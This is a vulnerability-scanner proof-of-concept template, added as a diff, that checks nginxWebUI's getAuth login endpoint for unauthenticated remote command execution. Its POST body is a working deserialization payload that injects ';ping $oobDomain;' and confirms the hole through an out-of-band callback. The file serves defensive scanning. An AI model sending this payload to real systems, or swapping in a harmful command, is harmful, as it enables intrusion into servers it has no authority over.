@@ -1,0 +1,80 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2574
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /adminPage/login/getAuth
+    Headers: 'Content-Type: application/json'
+    PostData: |-
+      {
+      "name": {
+      "@type": "sun.print.UnixPrintServiceLookup",
+      "lpcFirstCom": [
+      ";ping $oobDomain;",
+      ";ping $oobDomain;"
+      ]
+      }
+      }
+    AdditionalParams: ""
+    Remark: 探测请求：命令注入 ping/curl 反连域名（$oobDomain 由引擎注入）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: nginxWebUI__getAuth前台RCE
+    Description: |-
+      font style="color:rgb(51, 51, 51);"nginxWebUI getAuth前台RCE/font
+      命令注入 ping/curl 反连域名（$oobDomain 由引擎注入），反连平台按 token 命中即判定。
+      目标无法出网或反连平台未配置时漏报（安全侧失败）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: ●FOFA:icon_hash="-1619753057"
+  en:
+    Name: nginxWebUIgetAuthRCE Remote Command Execution (OOB)
+    Description: |-
+      Command injection pings/curls the OOB domain ($oobDomain injected by the engine); a token callback confirms it.
+      Misses on targets without egress or when the OOB platform is not configured.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: nginxWebUIgetAuthRCE
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/3e9a2d6da256f63902e77739ea41c07a
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
